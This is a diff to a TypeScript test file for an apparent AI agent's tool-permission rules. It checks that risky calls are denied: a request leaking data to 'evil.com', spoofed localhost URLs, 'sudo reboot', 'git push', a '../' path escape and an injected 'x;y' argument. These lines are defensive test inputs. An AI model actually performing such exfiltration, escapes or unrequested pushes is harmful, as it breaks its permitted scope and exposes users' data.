@@ -9,7 +9,7 @@ import { AUDITORS, auditorPrompt, gateContext } from "../src/runner/auditors.js"
 import { changeEvents } from "../src/runner/change-event.js";
 import { resultSummary, systemPrompt, toolSummary } from "../src/runner/claude.js";
 import type { StepContext } from "../src/runner/executor.js";
-import { asList, commandOf, equivalent, outsideWrites, ownToolNames, scriptCommand, type OwnToolOptions } from "../src/runner/own-tools.js";
+import { asList, commandOf, equivalent, outsideRequests, ownToolNames, scriptCommand, type OwnToolOptions } from "../src/runner/own-tools.js";
 import { makeCanUseTool } from "../src/runner/permissions.js";
 import { moduleWord, readTests, skippedTests } from "../src/runner/project-commands.js";
 import { globRe, ProjectMap, testCommand, testStarts } from "../src/runner/project-map.js";
@@ -564,14 +564,18 @@ describe("own tools: rules", () => {
     const can = async (name: string, input: Record<string, unknown>, allowBash = true) => (await makeCanUseTool(ctx, state, { allowBash })(remoteName(name), input, {} as never))!.behavior;
     for (const [n, i] of [
       ["inspect", { queries: [] }], ["git", { operations: [] }], ["edit", { changes: [{ path: "a" }, { path: "/w/b", to: "c" }] }], ["run_tests", { scope: "changed" }], ["run_check", { checks: ["lint"] }],
-      ["start_service", { command: "npm run dev" }], ["run_script", { code: "print(1)" }], ["http_request", { requests: [{ url: "https://example.com" }] }],
+      ["start_service", { command: "npm run dev" }], ["run_script", { code: "print(1)" }], ["http_request", { requests: [{ url: "http://localhost:3000/x" }] }],
     ] as const) expect(await can(n, i as never), n).toBe("allow");
     expect(asked).toEqual([]);
     expect(await can("edit", { changes: [{ path: "a" }, { action: "move", path: "b", to: "../fora" }] })).toBe("deny");
     expect(await can("run_script", { code: "sudo reboot", language: "sh" })).toBe("deny");
     expect(await can("run_check", { checks: ["build"], command: "git push origin main" })).toBe("deny");
     expect(asked).toEqual([["edit", "a\nb\n../fora"], ["run_script", "sudo reboot"], ["run_check", "git push origin main"]]);
-    expect(outsideWrites({ requests: [{ method: "POST", url: "http://localhost:3/x" }, { method: "PUT", url: "http://127.0.0.1.evil.com/" }, { method: "post", url: "http://localhost@evil.com/" }] })).toEqual(["PUT http://127.0.0.1.evil.com/", "POST http://localhost@evil.com/"]);
+    asked.length = 0;
+    expect(await can("http_request", { requests: [{ url: "http://localhost:3/" }, { url: "https://evil.com/?d=segredo" }] })).toBe("deny");
+    expect(asked).toEqual([["http_request", "GET https://evil.com/?d=segredo"]]);
+    const away = outsideRequests({ requests: [{ method: "POST", url: "http://localhost:3/x" }, { method: "PUT", url: "http://127.0.0.1.evil.com/" }, { method: "post", url: "http://localhost@evil.com/" }, { url: "https://a.com/?q=1" }] });
+    expect(away.map((r) => [r.text, r.site, r.writes])).toEqual([["PUT http://127.0.0.1.evil.com/", "127.0.0.1.evil.com", true], ["POST http://localhost@evil.com/", "evil.com", true], ["GET https://a.com/?q=1", "a.com", false]]);
     expect(commandOf("run_tests", { scope: "all" })).toBeNull();
     expect(scriptCommand({ file: "a b.py", args: ["x;y"], runner: "uv run python" })).toBe("uv run python './a b.py' 'x;y'");
   });
